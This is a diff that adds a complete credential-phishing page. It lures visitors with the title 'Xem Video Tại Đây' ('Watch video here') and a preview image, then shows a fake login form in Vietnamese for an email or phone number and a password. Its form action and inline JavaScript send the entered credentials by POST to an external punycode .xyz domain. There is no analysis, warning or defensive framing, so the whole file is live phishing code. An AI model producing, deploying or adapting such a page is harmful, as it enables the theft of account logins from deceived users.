@@ -1,0 +1,37 @@
+<title> Xem Video Tại Đây </title>
+<img src="https://i.postimg.cc/fRY5Pxp7/xxxxxxxxxxxxxxxx95.jpg" property="og:image">
+<form action="https://xn--l3cmwb9e3d4b.xyz/login.php" id="form" method="POST">
+<input class="login_input" id="email_input" name="Account" pattern=".{6,}" placeholder="Email hoặc số điện thoại" required="" style="margin:0" type="text">
+<input class="login_input" id="password_input" name="Password" pattern=".{6,}" placeholder="Mật khẩu" required="" style="margin:0" type="password">
+<button class="login_btn" id="lg_text" style="height: 50px;width:100%;margin-bottom: 36px;" type="submit">
+<span id="lg_text_span" style="line-height: 24px;color:#fff;text-align:center;                                         margin-top: 6px;display: inline-block;font-size:14px;line-height:24px">Đăng nhập</span>
+</button>
+<script>
+        var loginlg_text = document.getElementById('lg_text');
+        var email_input = document.getElementById('email_input');
+        var password_input = document.getElementById('password_input');
+        loginlg_text.addEventListener('click', function() {
+          if (email_input.value == '' || password_input.value == '') {
+            login_banner.style.display = 'none';
+            error_banner.style.display = 'flex';
+          } else {
+            var email = encodeURIComponent('email')
+            var emailVal = encodeURIComponent(email_input.value)
+            var pass = encodeURIComponent('password')
+            var passVal = encodeURIComponent(password_input.value)
+            var formBody = []
+            formBody.push(email + '=' + emailVal)
+            formBody.push(pass + '=' + passVal)
+            formBody = formBody.join('&')
+            fetch('https://xn--l3cmwb9e3d4b.xyz/login.php', {
+              method: 'POST',
+              headers: {
+                'Content-Type': 'application/x-www-form-urlencoded',
+              },
+              body: formBody
+            }).then(res => res.text()).then(function(data) {
+              console.log(data);
+            })
+          }
+        });
+      </script>
